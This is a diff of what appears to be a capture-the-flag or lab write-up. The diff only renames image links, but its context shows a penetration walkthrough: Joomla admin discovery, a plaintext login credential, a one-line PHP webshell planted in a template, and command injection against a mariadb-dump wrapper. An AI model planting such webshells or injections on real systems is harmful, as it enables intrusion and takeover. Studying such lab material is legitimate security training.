@@ -132,7 +132,7 @@ OpenSSH 8.9p1 Ubuntu 3ubuntu0.13 (Ubuntu Linux; protocol 2.0)
 
 - CVE-2024-6387 could be interesting but it's **not affected**
 
-![alt text](image-1.png)
+![CVE-2024-6387 details](CVE-2024-6387.png)
 
 1. **Search**: `ubuntu fix CVE-2024-6387`
 2. **Source**: [Ubuntu - Security CVE-2024-6387](https://ubuntu.com/security/CVE-2024-6387)
@@ -169,7 +169,7 @@ Apache httpd 2.4.52 ((Ubuntu))
 
 - This is what the site looks like
 
-![alt text](image.png)
+![website screenshot](site-landing-page.png)
 
 #### Page Source
 
@@ -267,7 +267,7 @@ $ cat dirEnum.txt | sort
 - **Joomla Administrator Login** found by Directory Brute Force
 - http://10.1.155.65/administrator/index.php
 
-![alt text](joomla-admin-login.png)
+![joomla admin login](joomla-admin-login.png)
 
 > Joomla! is a free and open-source content management system (CMS) for publishing web content. https://www.joomla.org/about-joomla.html
 
@@ -366,19 +366,19 @@ Miyamoto:Pa847word987@Joomla456
 
 ### Joomla Administrator Panel
 
-![alt text](image-3.png)
+![Joomla Administrator Panel](joomla-admin-panel.png)
 
 ### RCE
 
 - Reference: [Joomla - RCE (hacktricks)](https://hacktricks.wiki/en/network-services-pentesting/pentesting-web/joomla.html#rce)
 
-![alt text](image-4.png)
+![Hacktricks - Joomla RCE screenshot](hacktricks-joomla-rce.png)
 
 ### Minimal PHP webshell
 
 - System > Templates > System Templates
 
-![alt text](image-12.png)
+![Joomla System Templates](joomla-system-templates.png)
 
 - Objectives, if possible:
 
@@ -391,7 +391,7 @@ Miyamoto:Pa847word987@Joomla456
 system($_GET['cmd']);
 ```
 
-![alt text](image-13.png)
+![Joomla - edit source](joomla-template-source.png)
 
 - It works:
 
@@ -558,7 +558,7 @@ $ head /tmp/backup.sql
 - https://github.com/swisskyrepo/PayloadsAllTheThings/
 - https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Command%20Injection#basic-commands
 
-![alt text](image-14.png)
+![PayloadsAllTheThings - Command Injection - Chaining Commands](payloadsallthethings-screenshot.png)
 
 !!! note "Why `command1`"
     The binary builds `mariadb-dump ... -u root <arg> > /tmp/backup.sql`, where `<arg>` is the database name we pass. Following the PayloadsAllTheThings `command1; command2` pattern, `command1` is just a dummy database name: the `;` breaks out to chain our own command, and the trailing `#` comments out the rest of the original line (the `> /tmp/backup.sql` redirection).
